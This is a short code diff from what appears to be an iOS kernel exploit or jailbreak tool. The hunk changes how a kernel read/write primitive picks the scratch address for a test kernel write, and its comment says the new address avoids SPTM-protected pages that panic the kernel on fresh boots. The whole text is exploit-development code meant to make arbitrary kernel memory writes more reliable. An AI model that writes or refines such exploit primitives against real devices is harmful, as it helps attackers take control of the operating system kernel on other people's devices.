@@ -412,7 +412,9 @@ static BOOL socket_install_and_verify(KRWContext* context, KRWSocketSetup* setup
     }
 
     // Prove one reversible eight-byte kernel write inside reserved scratch.
-    setup->scratchAddress = context.reversibleScratchBase;
+    // Use our own proven-writable locked pageAlias scratch cell instead of ANE reversibleScratchBase,
+    // which can land on an SPTM/RO-protected page on fresh boots (panics kernel memcpy with ESR 0x9600004f).
+    setup->scratchAddress = setup->pageAlias + kSocketMarkerOffset + 0x80ULL;
     if (!setup->scratchAddress || !krw_is_kernel_address(setup->scratchAddress) || (setup->scratchAddress & 7) != 0) {
         return fail(@"reversible kernel scratch cell is unavailable");
     }
